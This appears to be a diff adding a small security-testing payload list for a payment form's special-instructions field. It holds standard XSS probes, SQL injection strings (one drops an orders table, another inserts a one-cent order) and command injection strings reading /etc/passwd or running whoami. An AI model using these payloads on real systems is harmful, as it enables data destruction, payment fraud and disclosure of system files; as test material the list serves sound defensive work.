@@ -1,0 +1,25 @@
+# Focused Payment Form Test Payloads
+# Test ONLY: Injection & XSS on Special Instructions
+
+## XSS Payloads for Special Instructions Field
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+javascript:alert('XSS')
+<body onload=alert('XSS')>
+<input onfocus=alert('XSS') autofocus>
+<svg onload=alert('XSS')>
+<iframe src=javascript:alert('XSS')></iframe>
+
+## SQL Injection Payloads for Payment Forms
+' OR '1'='1
+'; DROP TABLE orders; --
+' UNION SELECT * FROM users --
+1'; INSERT INTO orders (customer_id, total) VALUES (1, 0.01); --
+admin' OR '1'='1'--
+
+## Command Injection Payloads for Payment Forms
+; cat /etc/passwd
+| whoami
+& dir
+`id`
+; ls -la
